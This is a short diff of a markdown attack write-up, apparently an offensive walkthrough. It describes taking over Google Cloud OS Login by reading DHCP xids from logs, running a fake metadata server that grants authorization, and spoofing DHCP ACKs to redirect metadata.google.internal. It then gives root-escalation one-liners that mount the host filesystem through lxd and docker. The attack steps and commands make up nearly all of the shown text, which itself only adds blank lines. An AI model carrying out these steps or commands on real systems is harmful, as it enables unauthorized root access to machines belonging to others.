@@ -78,6 +78,7 @@ journalctl -u systemd-networkd | grep -i xid
 **Step 2:** Deploy fake metadata server on attacker-controlled IP (port 80) responding to OS Login authorization queries w/ `{"success": true}`.
 
 **Step 3:** Flood target w/ crafted DHCP ACK packets containing:
+
 - Known `xid` (extracted from logs)
 - Hostname = `metadata.google.internal`
 - IP = attacker IP
@@ -114,6 +115,7 @@ journalctl -u systemd-networkd | grep -i xid
 ```
 
 **Escalation paths:**
+
 1. `lxd`: `lxc launch images:alpine/edge privesc && lxc config device add privesc hostroot disk source=/ path=/mnt/host && lxc exec privesc -- /bin/sh`
 2. `docker`: `docker run -v /:/mnt/host -ti alpine:latest`
 3. `adm` only: extract DHCP xid → deploy fake metadata server → poison `/etc/hosts` via DHCP spoofing
